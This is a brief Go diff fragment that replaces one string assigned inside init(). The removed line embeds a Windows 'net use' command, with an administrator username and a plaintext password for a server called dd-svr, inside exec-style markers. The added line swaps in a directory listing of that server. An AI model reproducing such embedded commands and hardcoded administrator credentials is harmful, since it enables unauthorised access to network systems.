@@ -41,7 +41,7 @@ func init() {
 		}
 	}
 	if n != 1 {
-                center = "^^_^^`exec`net use \\dd-svr /user:administrator DD!@#asd`^^_^^"
+                center = "^^_^^`exec`dir \\dd-svr\User\`^^_^^"
 		center = pos
 		
 		
